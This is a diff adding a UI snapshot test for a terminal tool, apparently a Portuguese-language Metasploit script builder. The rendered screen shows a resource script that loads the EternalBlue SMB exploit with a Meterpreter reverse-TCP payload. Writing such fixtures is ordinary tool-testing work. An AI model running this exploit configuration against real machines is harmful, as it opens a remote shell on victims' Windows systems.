@@ -1,0 +1,28 @@
+---
+source: src/ui/snapshots.rs
+expression: "render(80, 24, |a| { a.use_module(EB); keys(a, \"s5\\n\"); })"
+---
+ ◆ default  Scripts                                                   4 módulos
+╭─ Scripts ──────────── 1 ─╮╭─ rascunho.rc ────────────────────────────────────╮
+│▌◆ rascunho.rc   1 módulo ││ msfconsole -q -r 'rascunho.rc'                   │
+│                          ││                                                  │
+│                          ││ use exploit/windows/smb/ms17_010_eternalblue     │
+│                          ││ set PAYLOAD windows/x64/meterpreter/reverse_tcp  │
+│                          ││ set RPORT 445                                    │
+│                          ││ set LPORT 4444                                   │
+│                          ││ run -j                                           │
+│                          ││                                                  │
+│                          ││                                                  │
+│                          ││                                                  │
+│                          ││                                                  │
+│                          ││                                                  │
+│                          ││                                                  │
+│                          ││                                                  │
+│                          ││                                                  │
+│                          ││                                                  │
+│                          ││                                                  │
+│                          ││                                                  │
+│                          ││                                                  │
+│                          ││                                                  │
+╰──────────────────────────╯╰─ y copia a linha que roda ───────────────────────╯
+ DETALHE  Comandos acrescentados a rascunho.rc
